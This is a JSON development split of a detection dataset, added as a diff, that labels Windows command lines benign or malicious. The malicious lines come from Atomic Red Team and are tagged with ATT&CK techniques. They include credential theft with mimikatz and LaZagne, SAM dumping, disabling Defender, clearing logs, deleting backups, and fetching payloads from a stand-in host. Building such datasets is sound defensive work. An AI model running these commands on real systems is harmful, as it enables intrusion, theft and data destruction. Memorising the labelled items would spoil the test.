@@ -1,0 +1,609 @@
+{
+ "plan": "docs/P9_COMMAND_LINE_PLAN.md",
+ "atomic_red_team_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+ "atomic_licence": "MIT (Atomic Red Team, Red Canary)",
+ "split_salt": "p9-split-2026",
+ "set": "development",
+ "items": [
+  {
+   "id": "dev-b019",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "bcdedit /enum"
+  },
+  {
+   "id": "dev-m023",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1070.006",
+   "test": "T1070.006#5",
+   "line": "powershell.exe -Command \"Get-ChildItem \\\"C:\\ProgramData\\Tools\\pkg_timestomp.txt\\\" | % { $_.CreationTime = \\\"01/01/1970 00:00:00\\\" }\""
+  },
+  {
+   "id": "dev-m029",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1560.001",
+   "test": "T1560.001#1",
+   "line": "\"%programfiles%/WinRAR/Rar.exe\" a -r %USERPROFILE%\\pkg-data.rar %USERPROFILE%\\*.txt"
+  },
+  {
+   "id": "dev-m001",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1218.003",
+   "test": "T1218.003#2",
+   "line": "cmstp.exe /s \"C:\\ProgramData\\Tools\\pkg_uacbypass.inf\" /au"
+  },
+  {
+   "id": "dev-m004",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1218.010",
+   "test": "T1218.010#1",
+   "line": "C:\\Windows\\system32\\regsvr32.exe /s /u /i:\"C:\\ProgramData\\Tools\\RegSvr32.sct\" scrobj.dll"
+  },
+  {
+   "id": "dev-m018",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1070.003",
+   "test": "T1070.003#12",
+   "line": "powershell.exe -Command \"Remove-Item (Get-PSReadlineOption).HistorySavePath\""
+  },
+  {
+   "id": "dev-b004",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "forfiles /p C:\\Logs /s /m *.log /d -30 /c \"cmd /c del @path\""
+  },
+  {
+   "id": "dev-b032",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "notepad.exe C:\\Windows\\System32\\drivers\\etc\\hosts"
+  },
+  {
+   "id": "dev-b036",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "dotnet build D:\\src\\Billing\\Billing.sln -c Release"
+  },
+  {
+   "id": "dev-m033",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1078.003",
+   "test": "T1078.003#13",
+   "line": "\"C:\\ProgramData\\Tools\\PsExec.exe\" -accepteula -s %COMSPEC% /c whoami"
+  },
+  {
+   "id": "dev-m031",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1553.003",
+   "test": "T1553.003#1",
+   "line": "regsvr32.exe C:\\ProgramData\\Tools\\GTSIPProvider.dll"
+  },
+  {
+   "id": "dev-b034",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "UsoClient StartScan"
+  },
+  {
+   "id": "dev-m036",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1550.003",
+   "test": "T1550.003#1",
+   "line": "\"C:\\ProgramData\\Tools\\bin\\x64\\mimikatz.exe\" \"kerberos::ptt None\""
+  },
+  {
+   "id": "dev-m007",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1555.003",
+   "test": "T1555.003#3",
+   "line": "\"C:\\ProgramData\\Tools\\LaZagne.exe\" browsers"
+  },
+  {
+   "id": "dev-b010",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "rundll32.exe printui.dll,PrintUIEntry /in /n \\\\printsrv01\\Floor2-Color"
+  },
+  {
+   "id": "dev-b007",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "python -m pip install --upgrade pip"
+  },
+  {
+   "id": "dev-m008",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1059.001",
+   "test": "T1059.001#15",
+   "line": "powershell.exe -Command \"Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType Hyphen -EncodedCommandParamVariation E -Execute -ErrorAction Stop\""
+  },
+  {
+   "id": "dev-b031",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "netsh trace start capture=yes tracefile=D:\\Traces\\net.etl maxsize=512"
+  },
+  {
+   "id": "dev-b039",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "wmic /node:app01.corp.example.com os get lastbootuptime"
+  },
+  {
+   "id": "dev-m022",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1685",
+   "test": "T1685#30",
+   "line": "Dism /online /Disable-Feature /FeatureName:Windows-Defender /Remove /NoRestart /quiet"
+  },
+  {
+   "id": "dev-m034",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1491.001",
+   "test": "T1491.001#3",
+   "line": "cmd.exe /c echo \"\" | \"C:\\ProgramData\\Tools\\plink.exe\" -batch \"update.local\" -ssh -l root -pw \"password\" \"esxcli system welcomemsg set -m 'RANSOMWARE-NOTIFICATION'\""
+  },
+  {
+   "id": "dev-b008",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "certutil -addstore Root C:\\Certs\\corp-root-ca.cer"
+  },
+  {
+   "id": "dev-m017",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1552.004",
+   "test": "T1552.004#14",
+   "line": "\"C:\\ProgramData\\Tools\\x64\\mimikatz.exe\" \"crypto::certificates /systemstore:local_machine /store:my /export\"  exit"
+  },
+  {
+   "id": "dev-m032",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1553.005",
+   "test": "T1553.005#3",
+   "line": "powershell.exe -Command \"Unblock-File -Path $env:tmp\\ReadMe.md\""
+  },
+  {
+   "id": "dev-m024",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1218.001",
+   "test": "T1218.001#2",
+   "line": "hh.exe https://files.example.net/pkg.chm"
+  },
+  {
+   "id": "dev-b029",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "wbadmin start backup -backupTarget:E: -include:C: -allCritical -quiet"
+  },
+  {
+   "id": "dev-m013",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1485",
+   "test": "T1485#3",
+   "line": "cipher.exe /w:C:"
+  },
+  {
+   "id": "dev-b018",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "tracert intranet.corp.example.com"
+  },
+  {
+   "id": "dev-b026",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -WindowStyle Hidden -File C:\\Scripts\\Signed\\Sync-Calendars.ps1"
+  },
+  {
+   "id": "dev-b024",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "net localgroup Administrators"
+  },
+  {
+   "id": "dev-m035",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1685.005",
+   "test": "T1685.005#1",
+   "line": "wevtutil cl System"
+  },
+  {
+   "id": "dev-b001",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "winget install --id Git.Git -e --source winget"
+  },
+  {
+   "id": "dev-m025",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1220",
+   "test": "T1220#2",
+   "line": "\"C:\\ProgramData\\Tools\\msxsl.exe\" \"https://files.example.net/msxslxmlfile.xml\" \"https://files.example.net/msxslscript.xsl\""
+  },
+  {
+   "id": "dev-b020",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "defrag C: /O"
+  },
+  {
+   "id": "dev-b002",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "query user /server:termsrv01"
+  },
+  {
+   "id": "dev-m026",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1559",
+   "test": "T1559#5",
+   "line": "\"C:\\ProgramData\\Tools\\build\\namedpipes_executor.exe\" --pipe 5"
+  },
+  {
+   "id": "dev-m005",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1055.004",
+   "test": "T1055.004#3",
+   "line": "powershell.exe -Command \"$C:\\ProgramData\\Tools\\x64\\NtQueueApcThreadEx.exe -debug\""
+  },
+  {
+   "id": "dev-m012",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1205.002",
+   "test": "T1205.002#1",
+   "line": "powershell.exe -Command \"New-NetFirewallRule -DisplayName \\\"pkg_Signal_Knock_Rule\\\" -Direction Inbound -Protocol TCP -LocalPort 31337 -Action Allow -Description \\\"Simulated traffic signaling trigger rule\\\"; Write-Host \\\"[+] Simulated port knocking signal rule created.\\\"\""
+  },
+  {
+   "id": "dev-b021",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "pathping 10.20.0.1"
+  },
+  {
+   "id": "dev-m014",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1546",
+   "test": "T1546#7",
+   "line": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\AddIns\\TestDVCPlugin\" /v Path /t REG_SZ /d \"C:\\Windows\\System32\\amsi.dll\" /f"
+  },
+  {
+   "id": "dev-b014",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "nslookup fileserver01.corp.example.com"
+  },
+  {
+   "id": "dev-m020",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1218.007",
+   "test": "T1218.007#11",
+   "line": "c:\\windows\\system32\\msiexec.exe /q /i \"https://files.example.net/pkg_JScript.msi\""
+  },
+  {
+   "id": "dev-b015",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Invoke-WebRequest -Uri https://intranet.corp.example.com/tools/inventory.zip -OutFile D:\\Tools\\inventory.zip\""
+  },
+  {
+   "id": "dev-m016",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1556.001",
+   "test": "T1556.001#1",
+   "line": "powershell.exe -Command \"& \\\"C:\\ExternalPayloads\\Mimikatz\\x64\\mimikatz.exe\\\" \\\"privilege::debug\\\" \\\"misc::skeleton\\\" \\\"exit\\\"\""
+  },
+  {
+   "id": "dev-m040",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1574.001",
+   "test": "T1574.001#4",
+   "line": "\"C:\\ProgramData\\Tools\\GUP.exe\""
+  },
+  {
+   "id": "dev-m030",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1078.001",
+   "test": "T1078.001#2",
+   "line": "net user guest /active:yes"
+  },
+  {
+   "id": "dev-m010",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1685.001",
+   "test": "T1685.001#1",
+   "line": "powershell.exe -Command \"C:\\Windows\\System32\\inetsrv\\appcmd.exe set config \\\"Default Web Site\\\" /section:httplogging /dontLog:true\""
+  },
+  {
+   "id": "dev-m011",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1059.007",
+   "test": "T1059.007#2",
+   "line": "wscript \"C:\\ProgramData\\Tools\\sys_info.js\""
+  },
+  {
+   "id": "dev-m009",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1055",
+   "test": "T1055#12",
+   "line": "powershell.exe -Command \"$C:\\ProgramData\\Tools\\x64\\CreateThreadNative.exe -debug\""
+  },
+  {
+   "id": "dev-m028",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1490",
+   "test": "T1490#7",
+   "line": "wbadmin delete systemstatebackup -keepVersions:0"
+  },
+  {
+   "id": "dev-b022",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "sc query state= all"
+  },
+  {
+   "id": "dev-b023",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Install-Module PSWindowsUpdate -Scope CurrentUser -Force\""
+  },
+  {
+   "id": "dev-b003",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "curl.exe -o D:\\Downloads\\node-v22-x64.msi https://nodejs.org/dist/v22.12.0/node-v22.12.0-x64.msi"
+  },
+  {
+   "id": "dev-m015",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1218",
+   "test": "T1218#7",
+   "line": "powershell.exe -Command \"Invoke-ATHRemoteFXvGPUDisablementCommand -ModuleName foo -ModulePath $PWD\""
+  },
+  {
+   "id": "dev-b009",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "shutdown /r /t 300 /c \"Scheduled maintenance restart\""
+  },
+  {
+   "id": "dev-b005",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\" /s /f DisplayName"
+  },
+  {
+   "id": "dev-b037",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "cmd.exe /c copy \\\\fileserver01\\deploy\\agent_setup.msi C:\\Installers\\"
+  },
+  {
+   "id": "dev-m021",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1686",
+   "test": "T1686#23",
+   "line": "C:\\ProgramData\\Tools\\plink.exe -ssh update.local -l root -pw n/a -m C:\\ProgramData\\Tools\\..\\updates\\pkg\\src\\esxi_disable_firewall.txt"
+  },
+  {
+   "id": "dev-b028",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "pnputil /add-driver D:\\Drivers\\extracted\\*.inf /install"
+  },
+  {
+   "id": "dev-b025",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "compact /c /s:D:\\Archive"
+  },
+  {
+   "id": "dev-b006",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "diskpart /s C:\\Scripts\\list_disks.txt"
+  },
+  {
+   "id": "dev-m039",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1059",
+   "test": "T1059#1",
+   "line": "powershell.exe -Command \"Start-Process -FilePath \\\"C:\\Program Files (x86)\\AutoIt3\\AutoIt3.exe\\\" -ArgumentList \\\"C:\\ProgramData\\Tools\\calc.au3\\\"\""
+  },
+  {
+   "id": "dev-b040",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "mklink /D C:\\Tools\\current C:\\Tools\\v2.4"
+  },
+  {
+   "id": "dev-b035",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "quser"
+  },
+  {
+   "id": "dev-b030",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "msinfo32 /report C:\\Reports\\sysinfo.txt"
+  },
+  {
+   "id": "dev-m002",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1564.001",
+   "test": "T1564.001#3",
+   "line": "attrib.exe +s %temp%\\pkg.txt"
+  },
+  {
+   "id": "dev-b011",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "w32tm /query /status"
+  },
+  {
+   "id": "dev-m027",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1072",
+   "test": "T1072#1",
+   "line": "\"%PROGRAMFILES(x86)%/Radmin Viewer 3/Radmin.exe\""
+  },
+  {
+   "id": "dev-b033",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "sc config Spooler start= auto"
+  },
+  {
+   "id": "dev-b013",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Compress-Archive -Path D:\\Projects\\Q4 -DestinationPath D:\\Archive\\Q4.zip\""
+  },
+  {
+   "id": "dev-m038",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1003.002",
+   "test": "T1003.002#5",
+   "line": "cmd.exe /c for /L %a in (1,1,10) do @(certutil -f -v -encodehex \"\\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy%a\\Windows\\System32\\config\\SAM\" %temp%\\SAMvss%a 2 >nul 2>&1) & dir /B %temp%\\SAMvss*"
+  },
+  {
+   "id": "dev-m003",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1048.003",
+   "test": "T1048.003#5",
+   "line": "powershell.exe -Command \"Send-MailMessage -From test@corp.com -To test@corp.com -Subject \\\"pkg Update Test\\\" -Attachments C:\\Windows\\System32\\notepad.exe -SmtpServer 127.0.0.1\""
+  },
+  {
+   "id": "dev-b016",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "perfmon /report"
+  },
+  {
+   "id": "dev-m006",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1218.011",
+   "test": "T1218.011#5",
+   "line": "rundll32.exe ieadvpack.dll,LaunchINFSection \"C:\\ProgramData\\Tools\\pkg.inf\",DefaultInstall_SingleUser,1,"
+  },
+  {
+   "id": "dev-b038",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "powershell.exe -Command \"Get-WinEvent -LogName Security -MaxEvents 50 | Format-List\""
+  },
+  {
+   "id": "dev-b027",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "dual_use",
+   "line": "dsquery user -name \"Smith*\""
+  },
+  {
+   "id": "dev-m019",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1055.012",
+   "test": "T1055.012#3",
+   "line": "powershell.exe -Command \"$C:\\ProgramData\\Tools\\x64\\CreateProcess.exe -program \\\"C:\\Windows\\System32\\werfault.exe\\\" -debug\""
+  },
+  {
+   "id": "dev-m037",
+   "label": "malicious",
+   "source": "atomic-red-team",
+   "technique": "T1564",
+   "test": "T1564#2",
+   "line": "net user $ UPDATE123! /add /active:yes"
+  },
+  {
+   "id": "dev-b017",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "gpresult /h C:\\Reports\\gp_report.html"
+  },
+  {
+   "id": "dev-b012",
+   "label": "benign",
+   "source": "implementer-written",
+   "category": "admin",
+   "line": "manage-bde -status C:"
+  }
+ ]
+}
